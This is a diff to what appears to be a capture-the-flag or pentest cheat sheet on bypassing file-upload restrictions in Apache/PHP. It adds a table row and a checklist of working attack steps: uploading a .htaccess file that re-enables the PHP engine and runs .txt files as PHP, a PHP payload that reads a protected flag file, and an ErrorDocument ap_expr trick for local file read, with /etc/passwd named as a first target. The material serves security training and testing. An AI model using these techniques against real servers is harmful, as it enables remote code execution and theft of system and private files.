@@ -32,7 +32,32 @@ Caused by `cgi.fix_pathinfo=1` in php.ini + incorrect Nginx `location` config.
 |---|---|---|
 | Multiple extensions | `shell.php.jpg` | If `AddHandler php-script .php`, Apache processes `.php` anywhere in name |
 | Newline bypass (CVE-2017-15715) | `shell.php\n` (`0x0A`) | `<FilesMatch>` regex uses `$` which matches before `\n` |
-| `.htaccess` upload | Upload `.htaccess` with `AddType application/x-httpd-php .jpg` | All `.jpg` files execute as PHP |
+| `.htaccess` upload | Upload `.htaccess` with `php_flag engine on` + `AddType application/x-httpd-php .txt` | Re-enables PHP when the upload directory disables the engine; `.txt` files execute as PHP |
+
+#### `.htaccess` PHP execution checklist
+
+1. Confirm `.htaccess` is active with `SetHandler server-status`; an Apache Status page proves `AllowOverride FileInfo`.
+2. If uploaded PHP returns its source, the handler may not be missing: the upload directory can have the PHP engine disabled. Test this minimal pair in a fresh session:
+
+   ```apache
+   php_flag engine on
+   AddType application/x-httpd-php .txt
+   ```
+
+3. Upload a PHP payload with an allowed extension (`.txt`) and request it. Validate execution with `<?php echo "MARKER"; ?>`, then read the protected file:
+
+   ```php
+   <?php echo file_get_contents(__DIR__ . '/../../private/flag.txt'); ?>
+   ```
+
+4. `php_flag` or `php_value` accepted without HTTP 500 is evidence mod_php is loaded; an unknown directive causing 500 points to FPM/CGI or a proxy handler instead.
+5. If no PHP execution path works, `.htaccess` may still provide local file read via `ap_expr` `file()`:
+
+   ```apache
+   ErrorDocument 404 %{file:/private/flag.txt}
+   ```
+
+   Trigger it by requesting a nonexistent path under the upload directory; check `/etc/passwd` first if the target file path is unknown.
 
 ### Exploitation Flow
 
